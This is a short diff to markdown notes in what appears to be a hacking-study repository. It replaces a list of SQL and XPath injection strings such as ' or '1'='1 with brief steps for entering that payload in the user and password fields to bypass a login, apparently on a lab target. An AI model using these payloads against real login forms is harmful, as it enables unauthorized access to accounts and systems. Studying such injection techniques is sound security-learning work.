@@ -474,19 +474,14 @@ user and password login present here
 
 <img width="1311" alt="Screenshot 2024-02-13 at 11 39 29 AM" src="https://github.com/taylorjohn/hacking/assets/13502439/03e35443-0eca-46e5-8142-13c30d70f8cc">
 
-`' or '1'='1
-' or ''='
-' or 1]%00
-' or /* or '
-' or "a" or '
-' or 1 or '
-' or true() or '
-'or string-length(name(.))<10 or'
-'or contains(name,'adm') or'
-'or contains(.,'adm') or'
-'or position()=2 or'
-admin' or '
-admin' or '1'='2`
+try ' should give sql error if it does then you can do infection to bypass
+
+`' or '1'='1`
+
+`user: ' or '1'='1`
+`password:' or '1'='1`
+
+enter to bypass them
 
 9. 
 
